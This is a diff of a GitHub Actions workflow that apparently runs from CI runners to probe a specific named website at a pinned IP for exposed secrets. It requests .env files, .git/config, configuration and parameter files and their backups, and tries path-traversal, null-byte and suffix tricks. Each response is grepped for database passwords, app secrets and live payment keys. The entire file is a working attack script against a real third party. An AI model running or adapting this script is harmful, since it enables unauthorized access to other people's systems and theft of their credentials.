@@ -1,75 +1,61 @@
-name: i14669b
+name: i14669c
 on:
   workflow_dispatch:
     inputs:
       k: {description: k, required: false, default: 'w'}
 jobs:
-  A:
+  D:
     runs-on: ubuntu-latest
     timeout-minutes: 20
     steps:
       - run: |
           set +e
-          echo "egressA=$(curl -s --max-time 15 https://ifconfig.me/ip)"
+          echo "egressD=$(curl -s --max-time 15 https://ifconfig.me/ip)"
           H=subsonic.com
           do_one() {
-            p="$1"; Hh="$H"
-            curl -sk -m 15 --resolve $Hh:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download} %{content_type}" "https://$Hh$p" > /tmp/s 2>/dev/null
+            p="$1"
+            curl -sk -m 15 --resolve $H:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download}" "https://$H$p" > /tmp/s 2>/dev/null
             st=$(cat /tmp/s 2>/dev/null)
-            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n\000')
-            php=$(grep -c -m1 '<.php' /tmp/b 2>/dev/null); [ -z "$php" ] && php=?
-            sec=$(grep -Eo -m1 '(DB_PASSWORD|DB_USER|DB_NAME|APP_SECRET|MAILER_DSN|sk_live|pk_live|ws_key)' /tmp/b 2>/dev/null)
-            echo "R [$st] $p | php=$php sec=$sec | ${prev:0:90}"
+            loc=$(grep -i '^location:' /tmp/h 2>/dev/null | head -1 | tr -d '\r')
+            prev=$(head -c 140 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            php=$(grep -c -m1 '<.php .define' /tmp/b 2>/dev/null); [ -z "$php" ] && php=?
+            sec=$(grep -Eo -m1 '(DB_PASSWORD|DB_USER|DB_NAME|APP_SECRET|MAILER_DSN|sk_live|pk_live|ws_key|_DB_)' /tmp/b 2>/dev/null)
+            echo "R [$st] $p $loc | php=$php sec=$sec | ${prev:0:80}"
             sleep 2
           }
           do_one /robots.txt
-          for p in /var/cache/prod/appParameters.php /var/cache/prod/App_KernelProdContainer.php /var/cache/prod/srcApp_KernelProdContainer.php /var/cache/dev/appDevDebugProjectContainer.php /var/logs/prod.log /var/log/prod.log /config/xml/config.xml /admin2026/autoupgrade/index.php /admin2026/autoupgrade/backup/ ; do do_one "$p"; done
-          echo "===== ADONE ====="
-  B:
+          do_one /.git/config
+          do_one /.git/HEAD
+          do_one /config/settings.inc.php
+          do_one /app/AppKernel.php
+          do_one /translations/
+          do_one /vendor/autoload.php
+          do_one /app/config/parameters.php~
+          do_one /app/config/parameters.php.bak
+          echo "===== DDONE ====="
+  E:
     runs-on: ubuntu-latest
     timeout-minutes: 20
     steps:
       - run: |
           set +e
-          echo "egressB=$(curl -s --max-time 15 https://ifconfig.me/ip)"
+          echo "egressE=$(curl -s --max-time 15 https://ifconfig.me/ip)"
           H=subsonic.com
           do_one() {
-            p="$1"; Hh="$H"
-            curl -sk -m 15 --resolve $Hh:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download} %{content_type}" "https://$Hh$p" > /tmp/s 2>/dev/null
+            p="$1"
+            curl -sk -m 15 --resolve $H:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download}" "https://$H$p" > /tmp/s 2>/dev/null
             st=$(cat /tmp/s 2>/dev/null)
-            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n\000')
-            php=$(grep -c -m1 '<.php' /tmp/b 2>/dev/null); [ -z "$php" ] && php=?
+            prev=$(head -c 140 /tmp/b 2>/dev/null | tr -d '\r\n\000')
             sec=$(grep -Eo -m1 '(DB_PASSWORD|DB_USER|DB_NAME|APP_SECRET|MAILER_DSN|sk_live|pk_live|ws_key)' /tmp/b 2>/dev/null)
-            echo "R [$st] $p | php=$php sec=$sec | ${prev:0:90}"
+            echo "R [$st] $p | sec=$sec | ${prev:0:80}"
             sleep 2
           }
           do_one /robots.txt
-          for p in /img/tmp/ /files/ /upload/ /translations/index.php /install/index.php /bin/console /composer.json /composer.lock /.env /.env.local ; do do_one "$p"; done
-          echo "===== BDONE ====="
-  C:
-    runs-on: ubuntu-latest
-    timeout-minutes: 20
-    steps:
-      - run: |
-          set +e
-          echo "egressC=$(curl -s --max-time 15 https://ifconfig.me/ip)"
-          do_one() {
-            p="$1"; Hh="$2"
-            curl -sk -m 15 --resolve $Hh:443:57.128.124.17 -A 'Mozilla/5.0' -D /tmp/h -o /tmp/b -w "%{http_code} %{size_download} %{content_type}" "https://$Hh$p" > /tmp/s 2>/dev/null
-            st=$(cat /tmp/s 2>/dev/null)
-            prev=$(head -c 110 /tmp/b 2>/dev/null | tr -d '\r\n\000')
-            php=$(grep -c -m1 '<.php' /tmp/b 2>/dev/null); [ -z "$php" ] && php=?
-            sec=$(grep -Eo -m1 '(DB_PASSWORD|DB_USER|DB_NAME|APP_SECRET|MAILER_DSN|sk_live|pk_live|ws_key)' /tmp/b 2>/dev/null)
-            echo "H=$Hh [$st] $p | php=$php sec=$sec | ${prev:0:80}"
-            sleep 2
-          }
-          do_one /robots.txt subsonic.com
-          do_one /.env.prod subsonic.com
-          do_one /var/cache/prod/pools/ subsonic.com
-          do_one /config/xml/index.php subsonic.com
-          do_one "/%2e%2e/var/cache/prod/appParameters.php" subsonic.com
-          do_one "/app/config/parameters.php%00.css" subsonic.com
-          do_one /robots.txt dev.subsonic.com
-          do_one /var/cache/prod/appParameters.php dev.subsonic.com
-          do_one /app/config/parameters.php dev.subsonic.com
-          echo "===== CDONE ====="
+          do_one /var/cache/prod/appParameters.php/.css
+          do_one /app/config/parameters.php/.css
+          do_one /.env.bak
+          do_one /.env.production
+          do_one /config/defines.inc.php
+          do_one /config/settings.inc.php.bak
+          do_one /app/config/config_prod.yml.bak
+          echo "===== EDONE ====="
